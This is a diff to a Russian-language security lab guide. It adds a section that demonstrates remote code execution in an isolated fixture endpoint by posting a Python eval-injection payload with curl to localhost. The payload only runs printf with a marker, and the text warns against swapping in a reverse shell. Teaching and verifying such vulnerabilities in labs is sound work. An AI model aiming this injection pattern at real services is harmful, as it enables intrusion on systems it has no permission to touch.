@@ -106,6 +106,18 @@ Fixture endpoint `/_lab/rce/evaluate/` изолирован в vulnerable URLcon
 ## 4. Blackbox-гипотеза
 
 Возврат маркера, созданного локальной командой, указывает на выполнение команды на серверной стороне в контексте приложения. Одного отражения строки, принятия параметра или HTTP 200 недостаточно: маркер должен быть результатом операции, а не просто эхо входа.
+### 3.4 Эксплуатация уязвимости в Blackbox
+
+Используйте только безвредное выражение, запускающее фиксированный `printf` с маркером. Команда не читает файлы, переменные окружения, секреты и не создаёт сетевых соединений.
+
+```bash
+curl -sS -D lab05-exploit.headers -o lab05-exploit.json -b reader.cookies -X POST --data-urlencode "expression=__import__('subprocess').run(['printf','LAB-RCE-EXPLOIT-MARKER'],capture_output=True,text=True).stdout" http://127.0.0.1:8001/_lab/rce/evaluate/
+head -n 1 lab05-exploit.headers
+grep -F 'LAB-RCE-EXPLOIT-MARKER' lab05-exploit.json
+```
+
+Возвращённый маркер подтверждает выполнение системной команды через контролируемое выражение. Не заменяйте payload на reverse shell, чтение файлов или команды закрепления.
+
 
 ## 5. Whitebox — первопричина
 
